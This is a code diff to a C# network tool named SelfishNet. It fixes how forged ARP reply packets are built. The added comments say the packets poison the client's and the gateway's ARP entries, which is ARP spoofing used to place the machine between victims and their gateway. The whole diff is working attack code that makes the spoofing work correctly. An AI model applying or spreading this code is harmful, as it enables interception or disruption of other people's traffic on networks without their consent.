@@ -580,12 +580,14 @@ namespace SelfishNet
 
             try
             {
+                // Poison the client's gateway entry: advertise the gateway IP to the client IP.
                 int clientGateway = pcaparp.pcapnet_sendpacket(buildArpPacket(
                     clientMac, localMAC, 2, localMAC, gateway.ip.GetAddressBytes(),
-                    clientMac, gateway.ip.GetAddressBytes()));
+                    clientMac, client.ip.GetAddressBytes()));
+                // Poison the gateway's client entry: advertise the client IP to the gateway IP.
                 int gatewayClient = pcaparp.pcapnet_sendpacket(buildArpPacket(
                     gatewayMac, localMAC, 2, localMAC, client.ip.GetAddressBytes(),
-                    gatewayMac, client.ip.GetAddressBytes()));
+                    gatewayMac, gateway.ip.GetAddressBytes()));
                 int clientLocal = pcaparp.pcapnet_sendpacket(buildArpPacket(
                     localMAC, gatewayMac, 2, gatewayMac, gateway.ip.GetAddressBytes(),
                     localMAC, localIP));
